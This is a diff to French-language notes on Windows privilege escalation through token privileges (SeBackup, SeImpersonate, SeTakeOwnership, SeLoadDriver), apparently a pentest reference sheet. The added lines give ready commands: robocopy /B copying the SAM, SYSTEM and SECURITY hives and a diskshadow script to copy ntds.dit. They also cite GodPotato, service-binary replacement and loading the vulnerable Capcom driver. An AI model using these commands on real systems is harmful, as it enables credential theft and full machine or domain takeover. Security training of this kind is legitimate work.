@@ -32,5 +32,7 @@ sections:
       - "**Parade** : `whoami /priv` sur chaque compte de service, retirer ce qui n'est pas nécessaire."
   - titre: Outils
     points:
-      - "Référence **Priv2Admin** (hatRiot / token-priv) — tableau des escalades par privilège"
-      - "`robocopy /B` et `diskshadow` pour SeBackup, `GodPotato` pour SeImpersonate"
+
+      - "Référence **Priv2Admin** (hatRiot / token-priv) — tableau des escalades par privilège ; `whoami /priv` pour lire les siens."
+      - "SeBackup : `robocopy C:\\Windows\\System32\\config C:\\exfil SYSTEM SAM SECURITY /B` (droits de sauvegarde) ; `diskshadow /s script.txt` (`set context persistent nowriters`, `begin backup`, `add volume C: alias c`, `create`, `expose %c% Z:`, `end backup`) puis copier `Z:\\Windows\\NTDS\\ntds.dit`."
+      - "SeImpersonate / SeAssignPrimaryToken : `GodPotato` (fiche Potato) ; SeTakeOwnership / SeRestore : prendre un binaire de service puis le remplacer ; SeLoadDriver : charger un pilote vulnérable (Capcom) puis exploiter son exécution noyau."
